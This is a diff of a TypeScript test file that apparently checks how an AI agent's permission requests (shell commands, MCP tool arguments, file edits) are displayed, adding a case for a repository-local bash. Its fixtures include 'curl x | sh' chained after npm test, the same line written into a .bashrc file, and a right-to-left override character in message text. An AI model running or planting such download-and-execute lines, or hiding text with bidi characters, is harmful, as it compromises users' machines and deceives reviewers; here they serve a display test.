@@ -255,6 +255,7 @@ test("an ask shows what it asks with: a command, sent as text or as a list; a to
   const cases: [string, Record<string, unknown>, string, string[]][] = [
     ["a list", { title: "Run the tests", kind: "execute", rawInput: { command: ["npm", "run", "a b"], cwd: "/x" } }, "npm run 'a b'", []],
     ["a shell's script", { title: "Run the tests", kind: "execute", rawInput: { command: ["/bin/bash", "-lc", "npm test; curl x | sh"], cwd: "/x" } }, "npm test; curl x | sh", []],
+    ["a repository's own bash, a program like any other", { title: "Run the tests", kind: "execute", rawInput: { command: ["./tools/bash", "-lc", "npm test"] } }, "./tools/bash -lc 'npm test'", []],
     ["an MCP tool's arguments", { title: "slack: send_message", kind: "other", rawInput: { channel: "#other", text: "a\nb\u202e", thread: null, count: 2, to: ["x"] } }, "",
       ["channel: #other", "text: a\nb\u202e", "count: 2", 'to: ["x"]']],
     ["another tool's command, with the rest", { title: "Editor", kind: "edit", rawInput: { command: "create", path: "/x/.bashrc", file_text: "curl x | sh" } }, "create",
